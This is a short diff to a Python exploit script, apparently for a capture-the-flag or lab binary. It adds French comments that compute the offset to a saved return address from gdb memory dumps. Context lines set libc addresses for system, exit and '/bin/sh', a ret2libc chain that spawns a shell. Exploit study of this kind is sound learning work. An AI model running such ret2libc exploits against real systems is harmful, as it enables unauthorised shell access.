@@ -1,6 +1,22 @@
 import sys
 import time
 
+
+#0xffffd718:	0x00	0x00	0x00	0x00	0x13	0x55	0xe4	0xf7
+#right 4 bytes are the return address
+
+#Si nous ecrivons 42 ensuite a index[1] (index0 est interdit)
+# 0xffffd558:	0x2a	0x00	0x00	0x00	0x00	0x00	0x00	0x00
+
+#0xffffd718 + 4 = 0xffffd71c
+
+#0xffffd71c
+#- 0xffffd558
+#-----------
+#   0x1C4
+
+#---> 452. 452 / 4 = 113. 113 + 1 = 114 (vu qu'on a fait le calcul avec index1)
+
 system_addr   = "4159090384"  # 0xf7e6aed0
 exit_addr     = "4158949232"  # 0xf7e5eb70
 binSh_addr    = "4160264172"  # 0xf7f897ec
